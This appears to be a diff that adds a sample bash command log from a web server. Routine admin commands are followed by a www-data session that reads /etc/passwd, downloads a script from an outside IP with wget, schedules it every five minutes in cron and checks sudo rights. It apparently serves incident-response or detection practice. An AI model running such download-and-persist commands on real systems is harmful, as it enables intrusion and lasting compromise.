@@ -1,0 +1,17 @@
+2024-03-05T09:02:11Z web bash[1201]: admin ran: ps aux
+2024-03-05T09:05:40Z web bash[1201]: admin ran: systemctl status apache2
+2024-03-05T09:11:02Z web bash[1201]: admin ran: tail -n 50 /var/log/apache2/error.log
+2024-03-05T09:20:17Z web bash[1288]: admin ran: ps aux
+2024-03-05T09:24:51Z web bash[1288]: admin ran: crontab -l
+2024-03-05T09:31:09Z web bash[1288]: admin ran: netstat -tulpn
+2024-03-05T09:40:33Z web bash[1302]: admin ran: df -h
+2024-03-05T09:47:12Z web bash[1302]: admin ran: ps aux
+2024-03-05T09:55:58Z web bash[1302]: admin ran: apt list --upgradable
+2024-03-05T10:05:02Z web bash[2210]: www-data ran: whoami
+2024-03-05T10:05:31Z web bash[2210]: www-data ran: uname -a
+2024-03-05T10:06:12Z web bash[2210]: www-data ran: cat /etc/passwd
+2024-03-05T10:07:45Z web bash[2210]: www-data ran: ps aux
+2024-03-05T10:08:20Z web bash[2210]: www-data ran: wget http://198.51.100.7/x.sh -O /tmp/x.sh
+2024-03-05T10:09:03Z web bash[2210]: www-data ran: chmod +x /tmp/x.sh
+2024-03-05T10:10:14Z web bash[2210]: www-data ran: (crontab -l; echo "*/5 * * * * /tmp/x.sh") | crontab -
+2024-03-05T10:12:40Z web bash[2210]: www-data ran: sudo -l
